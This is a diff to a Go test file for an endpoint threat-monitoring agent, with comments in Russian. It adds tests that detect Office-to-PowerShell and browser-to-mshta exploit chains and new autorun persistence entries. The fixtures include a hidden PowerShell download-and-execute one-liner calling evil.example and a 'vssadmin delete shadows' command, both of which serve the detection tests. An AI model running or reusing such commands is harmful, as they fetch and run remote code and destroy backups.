@@ -137,6 +137,9 @@ func TestParseThreat(t *testing.T) {
 		"CMD\tt=2026-11-29T08:01:00Z\tpid=500\tppid=400\tproc=C:\\Windows\\System32\\vssadmin.exe\tcmd=vssadmin delete shadows /all /quiet\tuser=DOM\\bob\tsrc=4688",
 		"DEF\tt=2026-11-29T08:02:00Z\tid=5001\tdetail=Real-time protection disabled",
 		"STOP\tt=2026-11-29T08:03:00Z\tname=Veeam Backup Service",
+		"AR\tk=LM:Updater\tv=C:/Update/u.exe",
+		"AR\tk=file:C:/Users/bob/Startup/payload.lnk\tv=C:/Users/bob/Startup/payload.lnk",
+		"AR\tok=1",
 		"END",
 	}, "\r\n")
 	r := parseThreat(out, time.Now())
@@ -151,6 +154,9 @@ func TestParseThreat(t *testing.T) {
 	}
 	if len(r.Cmds) != 1 || r.Cmds[0].PID != 500 || r.Cmds[0].User != `DOM\bob` || len(r.Defender) != 1 || len(r.Stops) != 1 {
 		t.Fatalf("events: %+v %+v %+v", r.Cmds, r.Defender, r.Stops)
+	}
+	if !r.AutorunsOK || len(r.Autoruns) != 2 || r.Autoruns["LM:Updater"] != "C:/Update/u.exe" {
+		t.Fatalf("autoruns: ok=%v %+v", r.AutorunsOK, r.Autoruns)
 	}
 }
 
@@ -517,5 +523,120 @@ func TestStopsWho(t *testing.T) {
 	f = mk(nil, nil)
 	if !strings.Contains(f.Detail, "не найти") {
 		t.Errorf("no sources: %+v", f)
+	}
+}
+
+// 1.0.127: цепочка «документ/браузер → шелл» — эксплойт ловится по контексту
+// запуска, даже когда в самой команде нет kw-слов.
+func TestExploitChain(t *testing.T) {
+	if r := exploitRule(rawCmd{Proc: `C:\Windows\System32\cmd.exe`}, ""); r != nil {
+		t.Fatalf("без родителя не цепочка: %+v", r)
+	}
+	if r := exploitRule(rawCmd{Proc: `C:\Program Files\Windows NT\Accessories\wordpad.exe`}, "winword.exe"); r != nil {
+		t.Fatalf("не-shell ребёнок: %+v", r)
+	}
+	if r := exploitRule(rawCmd{Proc: `C:\Windows\System32\cmd.exe`}, "explorer.exe"); r != nil {
+		t.Fatalf("неизвестный родитель: %+v", r)
+	}
+	if r := exploitRule(rawCmd{Proc: `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`}, "winword.exe"); r == nil || r.sev != "critical" || r.kind != "exploit" {
+		t.Fatalf("office→powershell: %+v", r)
+	}
+	if r := exploitRule(rawCmd{Proc: `C:\Windows\System32\mshta.exe`}, "chrome.exe"); r == nil || r.sev != "warning" {
+		t.Fatalf("browser→mshta: %+v", r)
+	}
+
+	tm := newThreatMonitor("")
+	tm.selfPID, tm.sysRoot, tm.selfExe = 1, `C:\Windows`, `c:\program files\netmonitor agent\netmonitoragent.exe`
+	t0 := time.Date(2026, 11, 29, 10, 0, 0, 0, time.UTC)
+	tm.st.Started = t0.Add(-48 * time.Hour)
+	ps := `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`
+	evil := `powershell -nop -w hidden -c iex (iwr http://evil.example/a)`
+	raw := &threatRaw{At: t0, NumCPU: 4, NetOK: true}
+	raw.Procs = []rawProc{
+		{PID: 400, Name: "WINWORD.EXE", Path: `C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE`, Start: t0.Add(-time.Hour)},
+		{PID: 700, Name: "powershell.exe", PPID: 400, Path: ps, Cmd: evil, Start: t0},
+		{PID: 401, Name: "chrome.exe", Path: `C:\Program Files\Google\Chrome\Application\chrome.exe`, Start: t0.Add(-time.Hour)},
+		{PID: 701, Name: "mshta.exe", PPID: 401, Path: `C:\Windows\System32\mshta.exe`, Start: t0},
+	}
+	raw.Cmds = []rawCmd{{Time: t0, PID: 700, PPID: 400, Parent: `C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE`, Proc: ps, Cmd: evil, Src: "4688"}}
+	tm.update(raw, 0, t0)
+	// без событий — только live-путь: ребёнок берётся из живых процессов, родитель по PPID
+	raw2 := &threatRaw{At: t0.Add(7 * time.Second), NumCPU: 4, NetOK: true, Procs: raw.Procs}
+	tm.update(raw2, 0, raw2.At)
+
+	var office, web *report.ThreatFinding
+	for i := range tm.events {
+		f := tm.events[i]
+		if f.Kind != "exploit" {
+			continue
+		}
+		if strings.Contains(f.Title, "winword.exe") {
+			office = &tm.events[i]
+		}
+		if strings.Contains(f.Title, "chrome.exe") {
+			web = &tm.events[i]
+		}
+	}
+	if office == nil || office.Sev != "critical" {
+		t.Fatalf("office chain: %+v", office)
+	}
+	if web == nil || web.Sev != "warning" {
+		t.Fatalf("browser chain (live, по PPID): %+v", web)
+	}
+}
+
+// 1.0.127: новые записи автозагрузки (persist). Первый снимок — база; сбой
+// скрипта не должен выглядеть как «всё исчезло».
+func TestAutorunPersist(t *testing.T) {
+	tm := newThreatMonitor("")
+	tm.selfPID, tm.sysRoot, tm.selfExe = 1, `C:\Windows`, `c:\program files\netmonitor agent\netmonitoragent.exe`
+	t0 := time.Date(2026, 11, 29, 10, 0, 0, 0, time.UTC)
+	tm.st.Started = t0.Add(-48 * time.Hour)
+	persist := func() []report.ThreatFinding {
+		var out []report.ThreatFinding
+		for _, f := range tm.events {
+			if f.Kind == "persist" {
+				out = append(out, f)
+			}
+		}
+		return out
+	}
+	// первый полный снимок — база, находок нет
+	raw := &threatRaw{At: t0, NumCPU: 4, NetOK: true, AutorunsOK: true,
+		Autoruns: map[string]string{"LM:Updater": "C:/Update/u.exe"}}
+	tm.update(raw, 0, t0)
+	if n := len(persist()); n != 0 {
+		t.Fatalf("база: %d находок", n)
+	}
+	if !tm.st.AutorunsSeen || len(tm.st.Autoruns) != 1 {
+		t.Fatalf("база не записана: %+v", tm.st.Autoruns)
+	}
+	// появилась новая запись → предупреждение
+	t1 := t0.Add(7 * time.Second)
+	raw1 := &threatRaw{At: t1, NumCPU: 4, NetOK: true, AutorunsOK: true,
+		Autoruns: map[string]string{"LM:Updater": "C:/Update/u.exe", "CU:evil": "C:/Users/bob/e.exe"}}
+	tm.update(raw1, 0, t1)
+	if p := persist(); len(p) != 1 || p[0].Sev != "warning" || !strings.Contains(p[0].Title, "evil") {
+		t.Fatalf("новая запись: %+v", p)
+	}
+	// сбой скрипта (нет ok=1) — состояние не трогаем, новых тревог нет
+	t2 := t1.Add(7 * time.Second)
+	tm.update(&threatRaw{At: t2, NumCPU: 4, NetOK: true}, 0, t2)
+	if len(tm.st.Autoruns) != 2 {
+		t.Fatalf("сбой скрипта не должен чистить базу: %+v", tm.st.Autoruns)
+	}
+	if n := len(persist()); n != 1 {
+		t.Fatalf("сбой скрипта: %d находок", n)
+	}
+	// запись удалена — новой тревоги нет, база схлопывается
+	t3 := t2.Add(7 * time.Second)
+	raw3 := &threatRaw{At: t3, NumCPU: 4, NetOK: true, AutorunsOK: true,
+		Autoruns: map[string]string{"LM:Updater": "C:/Update/u.exe"}}
+	tm.update(raw3, 0, t3)
+	if len(tm.st.Autoruns) != 1 {
+		t.Fatalf("база после удаления: %+v", tm.st.Autoruns)
+	}
+	if n := len(persist()); n != 1 {
+		t.Fatalf("удаление: %d находок", n)
 	}
 }
